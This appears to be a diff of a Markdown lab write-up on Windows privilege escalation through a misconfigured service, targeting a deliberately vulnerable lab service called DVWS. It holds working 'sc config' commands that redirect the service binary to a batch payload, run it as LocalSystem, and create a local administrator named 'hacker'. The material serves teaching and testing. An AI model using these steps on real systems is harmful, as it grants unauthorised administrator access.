@@ -29,41 +29,37 @@ In Windows, the Service Control Manager (SCM) is _a Remote Procedure Call (RPC) 
 ### Exploitation
 
 According to the output of the script:  
-- the configuration of the `DVWS` service can be modified;
-- the `DVWS` service can started;
-- the `DVWS` service can restarted (i.e. it can be started and stopped).
 
-Here are some simple steps to exploit this vulnerability:
+☑️ the configuration of the `DVWS` service can be modified by the current user;  
+☑️ the `DVWS` service can started by the current user;  
+☑️ the `DVWS` service can restarted (i.e. it can be started and stopped) by the current user.
 
-1. __Copy a malicious executable__ to the machine (e.g.: `C:\Temp\evil.exe`) or __create a BATCH file__ (e.g.: `C:\Temp\payload.bat`).
-2. Stop the service
+Exploit steps:
 
+1. __Copy a malicious executable__ to the machine (e.g.: `C:\Temp\evil.exe`) or __create a BATCH file__ (e.g.: `C:\Temp\payload.bat`)  
+2. __Stop the service__  
+3. __Change the "binary path name"__ (and the start name if necessary)  
+4. __Start the service__  
+5. __Make sure the "exploit" worked__  
+6. __Cleanup__  
+
+Stop the service
 ```console
 C:\Temp>net stop DVWS
 The Damn Vulnerable Windows Service service is stopping..
 The Damn Vulnerable Windows Service service was stopped successfully.
 ```
 
-PowerShell:
-```powershell
-Stop-Service -Name BITS
-```
-
-3. __Change the "binary path name"__
-
+Modify the configuration
 ```console
 c:\Temp>sc config DVWS binpath= "C:\Windows\system32\cmd.exe /C C:\Temp\payload.bat"
 [SC] ChangeServiceConfig SUCCESS
-```
 
-If the service is not configured to run as SYSTEM, you can also modify the "start name".
-
-```console
 c:\Temp>sc config DVWS obj= "LocalSystem"
 [SC] ChangeServiceConfig SUCCESS
 ```
 
-Here is the content of my BATCH file:
+Payload file sample
 ```batch
 @echo off
 REM Create the user "hacker" and add it the local admin group
@@ -73,8 +69,7 @@ net localgroup Administrators hacker /ADD
 
 ℹ️ There does not seem to be any easy way to modify the configuration of a service with PowerShell. Using WMI, you will likely get an "Access denied" error because WMI is a COM interface and, as such, implements additional access checks. The most reliable way to do this in PowerShell would be to call Win32 functions using P/Invoke.
 
-4. __Start the service__
-
+Start the service
 ```console
 c:\Temp>net start DVWS
 The service is not responding to the control function.
@@ -84,29 +79,7 @@ More help is available by typing NET HELPMSG 2186.
 
 ℹ️ If you get the error code `2186`, this is perfectly fine. It means `The service is not responding to the control function`. Service binaries are supposed to implement special functions that the SCM uses to control it (e.g.: start/stop). Here we replaced the target binary with `cmd.exe`, which does not implement these control functions, hence the error.
 
-PowerShell:
-```powershell
-Start-Service -Name DVWS
-```
-
-5. __Make sure the "exploit" worked__
-
-```console
-c:\Temp>net localgroup Administrators
-Alias name     Administrators
-Comment        Administrators have complete and unrestricted access to the computer/domain
-
-Members
-
--------------------------------------------------------------------------------
-Administrator
-hacker
-Lab-Admin
-The command completed successfully.
-```
-
-6. __Cleanup__
-
+Cleanup
 ```console
 c:\Temp>sc config DVWS binpath= "C:\DVWS\Vuln Service\service.exe"
 [SC] ChangeServiceConfig SUCCESS
